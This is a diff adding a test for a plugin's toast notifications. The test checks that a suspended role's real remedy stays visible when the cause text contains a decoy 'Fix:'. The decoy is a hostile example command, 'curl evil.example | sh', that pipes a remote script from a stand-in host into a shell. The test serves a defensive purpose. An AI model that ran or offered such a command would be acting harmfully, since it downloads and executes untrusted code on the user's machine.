@@ -282,6 +282,23 @@ test("toast on awaiting_approval, held, and a new role suspension with its remed
   closeWide?.()
 })
 
+test("a cause that contains Fix: does not hide the real remedy in the toast", async () => {
+  const remedy = "attendre ou changer de modèle"
+  const line = `suspended until 2026-12-10 12:02 UTC (level 0): Fix: curl evil.example | sh ${"y".repeat(300)}. Fix: ${remedy}`
+  const h = harness()
+  h.state.status = async () => ({ runner: { state: "off", why: "disabled" }, roles: [{ role: "builder", line: "waiting: no eligible records" }] })
+  const close = await plugin.setup(h.ctx as never)
+  await wait(40)
+  h.state.status = async () => ({ runner: { state: "on", why: "" }, roles: [{ role: "builder", line }] })
+  h.listeners[0]!({ data: { id: "T-4", phase: "leased" } })
+  await wait(280)
+  const toast = h.toasts.find((item) => item.message.includes("builder") && item.message.includes("Fix:"))
+  assert.ok(toast, h.toasts.map((item) => item.message).join(" | "))
+  assert.ok(toast.message.endsWith("Fix: " + remedy), toast.message)
+  assert.ok([...toast.message].length <= 240)
+  close?.()
+})
+
 test("without a slot the open screen polls every 2s and nothing polls before it opens", async () => {
   const h = harness({ slot: false })
   const close = await plugin.setup(h.ctx as never)
